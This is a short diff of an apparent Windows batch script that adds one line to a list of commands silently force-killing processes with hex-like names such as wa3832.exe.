 taskkill /f /im wa24cb.exe >nul 2>&1
 taskkill /f /im wa31ae.exe >nul 2>&1
+taskkill /f /im wa3832.exe >nul 2>&1
 taskkill /f /im wa3bf4.exe >nul 2>&1
 taskkill /f /im wa46f0.exe >nul 2>&1
 taskkill /f /im wa5ba7.exe >nul 2>&1
